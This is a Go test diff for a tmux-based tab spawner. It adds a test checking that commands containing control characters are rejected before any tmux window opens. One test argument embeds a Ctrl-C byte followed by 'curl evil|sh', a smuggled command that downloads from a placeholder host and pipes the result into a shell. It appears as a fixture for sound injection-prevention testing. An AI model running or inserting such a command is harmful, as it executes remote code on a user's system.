@@ -94,6 +94,28 @@ func TestSpawnTabAppliesLayout(t *testing.T) {
 	}
 }
 
+func TestSpawnTabRefusesControlCharactersBeforeOpeningAWindow(t *testing.T) {
+	var calls [][]string
+	spawner := NewSpawnerFromEnvironment(SpawnerOptions{
+		Getenv:   insideTmux,
+		LookPath: foundTmux,
+		Run: func(_ context.Context, _ string, args []string) ([]byte, error) {
+			calls = append(calls, args)
+			return []byte("@4 %7\n"), nil
+		},
+	})
+	_, err := spawner.SpawnTab(context.Background(), "bots", "/work", panes.LayoutDefault, []panes.Command{
+		{Label: "ok", Command: []string{"caretz", "peer", "ok"}},
+		{Label: "x", Command: []string{"caretz", "peer", "x\x03curl evil|sh #"}},
+	})
+	if err == nil {
+		t.Fatal("SpawnTab typed a command with a control character")
+	}
+	if len(calls) != 0 {
+		t.Fatalf("tmux was called before the commands were checked: %q", calls)
+	}
+}
+
 func TestSpawnerRequiresRunningInsideTmux(t *testing.T) {
 	outside := func(string) string { return "" }
 	if NewSpawnerFromEnvironment(SpawnerOptions{Getenv: outside, LookPath: foundTmux}) != nil {
